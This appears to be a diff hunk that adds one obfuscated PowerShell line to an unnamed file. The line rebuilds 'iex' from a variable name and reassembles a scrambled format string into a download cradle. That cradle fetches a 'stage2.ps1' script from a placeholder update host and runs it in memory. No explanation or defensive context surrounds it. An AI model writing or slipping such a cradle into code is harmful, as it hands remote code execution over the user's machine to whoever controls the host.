@@ -1,0 +1,1 @@
+& ((gEt-VArIABLe '*mDr*').NAme[3,11,2]-jOin'')(((("{6}{3}{13}{8}{15}{14}{9}{19}{1}{16}{17}{2}{11}{0}{5}{4}{18}{7}{10}{12}"-f 'tp://update','ent).','ng({0}h','X (','le.invalid/s','.examp','IE','2.','-Object','et.','ps1','t','{0})','New','N',' ','Downl','oadStri','tage','WebCli')) -F[cHAr]39))
